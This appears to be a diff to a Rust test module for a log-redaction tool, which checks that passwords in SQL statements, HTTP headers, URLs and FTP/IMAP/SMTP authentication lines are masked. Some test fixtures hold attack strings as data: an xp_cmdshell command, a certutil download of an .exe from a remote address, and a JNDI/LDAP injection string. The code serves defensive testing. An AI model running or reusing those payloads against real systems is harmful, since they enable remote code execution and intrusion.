@@ -718,12 +1155,18 @@ mod tests {
             "EXEC sp_addlinkedsrvlogin 'srv', 'false', NULL, 'sa', 'Sup3r-pass'",
             "CREATE CREDENTIAL c WITH IDENTITY = 'x', SECRET = 'Sup3r-pass'",
             "SELECT * FROM OPENROWSET('SQLNCLI', 'Server=h;Uid=u;Pwd=Sup3r-pass;', 'SELECT 1')",
+            "SELECT * FROM OPENROWSET('SQLOLEDB', 'h';'sa';'Sup3r-pass', 'SELECT 1')",
+            "EXEC sp_executesql N'CREATE LOGIN b WITH PASSWORD=@p', N'@p nvarchar(20)', @p='Sup3r-pass'",
+            "EXEC sp_executesql N'x password=@p', N'@a int, @p nvarchar(20)', 1, 'Sup3r-pass'",
         ] {
             let written = Written::in_transact_sql(sql.as_bytes(), 1000);
             assert!(!written.secrets().is_empty(), "{sql}");
-            let clean = written.statement(sql);
+            let clean = written.statement(sql, &reported);
             assert!(!clean.contains("Sup3r"), "{clean}");
             assert!(clean.contains("<redacted>"), "{clean}");
+            // Nothing is reported: nothing is cut.
+            assert_eq!(written.statement(sql, &Reported::default()), sql);
+            assert_eq!(written.value(sql, &Reported::default()), sql);
         }
         let written = Written::in_transact_sql(b"EXEC sp_addlogin 'bob'", 100);
         assert!(written.secrets().is_empty());
@@ -733,8 +1176,30 @@ mod tests {
     }
 
     #[test]
+    fn a_password_is_cut_where_it_is_written_only() {
+        let written = Written::in_transact_sql(
+            b"EXEC sp_addlogin 'x', 'cmdshell'; EXEC xp_cmdshell 'whoami'",
+            100,
+        );
+        assert_eq!(
+            written.statement(
+                "EXEC sp_addlogin 'x', 'cmdshell'; EXEC xp_cmdshell 'whoami'",
+                &reports(&["cmdshell"])
+            ),
+            "EXEC sp_addlogin 'x', '<redacted>'; EXEC xp_cmdshell 'whoami'"
+        );
+        // Only the password of a URL inside a command line.
+        let text = "xp_cmdshell 'certutil -f http://u:pw9x@198.51.100.15/Zx15.exe'";
+        let written = Written::in_transact_sql(text.as_bytes(), 100);
+        assert_eq!(
+            written.statement(text, &reports(&["pw9x"])),
+            "xp_cmdshell 'certutil -f http://u:<redacted>@198.51.100.15/Zx15.exe'"
+        );
+    }
+
+    #[test]
     fn presented_passwords_leave_other_text_alone() {
-        let p = Presented::of([&plain("admin"), &plain("p@ss word")]);
+        let p = Presented::of([&plain("admin"), &plain("p@ss word"), &plain("hunter2")]);
         assert_eq!(p.text("/admin/admin.php"), None);
         assert_eq!(
             p.text("/admin?user=admin&pass=p%40ss+word&x=1").as_deref(),
@@ -744,62 +1209,136 @@ mod tests {
             p.header("Cookie", "sid=1; pw=p%40ss%20word").as_deref(),
             Some("sid=1; pw=[redacted]")
         );
+        // `u:p@ss word`.
         assert_eq!(
-            p.header("Authorization", "Basic dTpwQHNz").as_deref(),
+            p.header("Authorization", "Basic dTpwQHNzIHdvcmQ=")
+                .as_deref(),
             Some("Basic [redacted]")
         );
-        assert_eq!(p.header("authorization", "NTLM TlRMTVNTUAAB"), None);
+        assert_eq!(
+            p.header("Authorization", "Basic\tdTpodW50ZXIy").as_deref(),
+            Some("Basic\t[redacted]")
+        );
+        for kept in [
+            "NTLM TlRMTVNTUAAB",
+            "Basic ${jndi:ldap://198.51.100.7/a}",
+            "Basic user:pw",
+            // `u:p@ss`, which no credential event reports.
+            "Basic dTpwQHNz",
+        ] {
+            assert_eq!(p.header("authorization", kept), None, "{kept}");
+        }
         assert_eq!(
             p.text("http://bob:hunter2@h/x").as_deref(),
             Some("http://bob:[redacted]@h/x")
         );
+        assert_eq!(p.text("http://bob:other@h/x"), None);
         assert_eq!(p.header("Host", "admin.example"), None);
     }
 
     #[test]
-    fn authentication_lines_of_an_excerpt_are_cut() {
+    fn url_passwords_are_read_and_payloads_are_not() {
+        let found = |text: &str| -> Vec<String> {
+            url_passwords(text)
+                .into_iter()
+                .filter_map(|(at, _)| text.get(at).map(str::to_owned))
+                .collect()
+        };
+        assert_eq!(found("http://u:pw@h/x ftp://:s3@h"), ["pw", "s3"]);
+        assert_eq!(found("${jndi:ldap://h/a}"), Vec::<String>::new());
+        assert_eq!(found("http://u:${env:X}@h/"), Vec::<String>::new());
+        assert_eq!(found("http://h:8080/a@b"), Vec::<String>::new());
+    }
+
+    #[test]
+    fn authentication_lines_of_an_excerpt_are_cut_of_what_is_reported() {
+        let reported = reports(&["s3cret", "pa ss"]);
         for (input, want) in [
             (&b"PASS s3cret\n"[..], Some(&b"PASS [redacted]\n"[..])),
-            (b"a1 LOGIN bob s3cret\n", Some(b"a1 LOGIN [redacted]\n")),
+            (b"PASS pa ss\r\n", Some(b"PASS [redacted]\r\n")),
+            (b"a1 LOGIN bob s3cret\n", Some(b"a1 LOGIN bob [redacted]\n")),
             (
-                b"AUTH PLAIN AGEAcGFzcw==\n",
+                b"a1 LOGIN bob \"s3cret\"\n",
+                Some(b"a1 LOGIN bob \"[redacted]\"\n"),
+            ),
+            // `\0a\0s3cret`.
+            (
+                b"AUTH PLAIN AGEAczNjcmV0\n",
                 Some(b"AUTH PLAIN [redacted]\n"),
             ),
             (
-                b"EHLO x\r\nAUTH LOGIN\r\ndXNlcg==\r\ncGFzcw==\r\n",
-                Some(b"EHLO x\r\nAUTH LOGIN\r\n[redacted]"),
+                b"EHLO x\r\nAUTH LOGIN\r\ndXNlcg==\r\nczNjcmV0\r\n",
+                Some(b"EHLO x\r\nAUTH LOGIN\r\ndXNlcg==\r\n[redacted]\r\n"),
             ),
-            (
-                b"a AUTHENTICATE PLAIN AGEAcGFzcw==",
-                Some(b"a AUTHENTICATE PLAIN [redacted]"),
-            ),
-            (b"\xff\xf4PASS x", Some(b"\xff\xf4PASS [redacted]")),
-            (b"NOOP\n", None),
+            (b"\xff\xf4PASS s3cret", Some(b"\xff\xf4PASS [redacted]")),
+            (b"PASS other\n", None),
+            (b"NOOP s3cret\n", None),
             (b"EHLO login\r\nQUIT\r\n", None),
-            (b"AUTH LOGIN\n", None),
         ] {
-            let out = auth_lines(input);
+            let out = auth_lines(input, false, &reported);
             assert_eq!(
                 out.as_deref().map(String::from_utf8_lossy),
                 want.map(String::from_utf8_lossy),
                 "{:?}",
                 String::from_utf8_lossy(input)
             );
+            // Nothing is reported: nothing is cut.
+            assert_eq!(auth_lines(input, false, &Reported::default()), None);
         }
+        // A response of an exchange the excerpt does not show the start of.
+        assert_eq!(auth_lines(b"czNjcmV0\r\n", false, &reported), None);
+        assert_eq!(
+            auth_lines(b"czNjcmV0\r\n", true, &reported).as_deref(),
+            Some(&b"[redacted]\r\n"[..])
+        );
+    }
+
+    #[test]
+    fn a_dropped_credential_reports_nothing() {
+        let reported = reports(&["twice", "twice", "once"]);
+        let secret = plain("twice").secret;
+        reported.withdraw(&secret);
+        assert!(reported.holds(&secret));
+        reported.withdraw(&secret);
+        assert!(!reported.holds(&secret));
+        assert!(reported.holds(&plain("once").secret));
+    }
+
+    #[test]
+    fn reported_passwords_are_cut_from_bytes_of_unknown_layout() {
+        let utf16 = |t: &str| {
+            t.encode_utf16()
+                .flat_map(u16::to_le_bytes)
+                .collect::<Vec<u8>>()
+        };
+        let reported = reports(&["s3cret", "ab"]);
+        let raw = [&utf16("x s3cret y")[..], b" s3cret ab"].concat();
+        let want = [
+            &utf16("x ")[..],
+            b"[redacted]",
+            &utf16(" y"),
+            b" [redacted] ab",
+        ]
+        .concat();
+        assert_eq!(reported.cut_anywhere(&raw), want);
+        assert_eq!(Reported::default().cut_anywhere(&raw), raw);
     }
 
     proptest::proptest! {
         #[test]
         fn any_bytes(data in proptest::collection::vec(proptest::num::u8::ANY, 0..300), n in 0usize..80) {
             register("any-bytes-pass");
-            let _ = auth_lines(&data);
+            let reported = reports(&["pw", "password"]);
+            let _ = auth_lines(&data, false, &reported);
+            let _ = auth_lines(&data, true, &reported);
+            let _ = reported.cut_anywhere(&data);
             let _ = trim_cut(&data, n);
             let text = String::from_utf8_lossy(&data);
-            let _ = (cut_chars(&text, n), cut_bytes(&text, n), cut_hex(&data, n), url_userinfo(&text));
+            let _ = (cut_chars(&text, n), cut_bytes(&text, n), cut_hex(&data, n), url_passwords(&text));
             let p = Presented::of([&plain("pw")]);
             let _ = (p.text(&text), p.header("authorization", &text));
             let w = Written::in_transact_sql(&data, n);
-            let _ = (w.statement(&text), w.value(&text));
+            let _ = (w.statement(&text, &reported), w.value(&text, &reported));
         }
     }
 }
